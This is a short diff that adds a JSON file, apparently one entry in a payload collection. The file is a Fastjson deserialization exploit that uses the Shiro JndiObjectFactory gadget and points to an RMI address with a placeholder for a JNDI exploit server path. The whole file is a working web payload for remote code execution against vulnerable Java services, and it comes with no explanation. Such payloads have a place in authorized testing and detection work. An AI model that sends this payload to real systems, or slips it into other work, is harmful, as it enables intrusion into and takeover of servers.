@@ -1,0 +1,7 @@
+{
+  "@type": "org.apache.shiro.jndi.JndiObjectFactory",
+  "resourceName": "rmi://127.0.0.1:1099/REPLACE_WITH_JNDI_TOOL_RMI_PATH",
+  "instance": {
+    "$ref": "$.instance"
+  }
+}
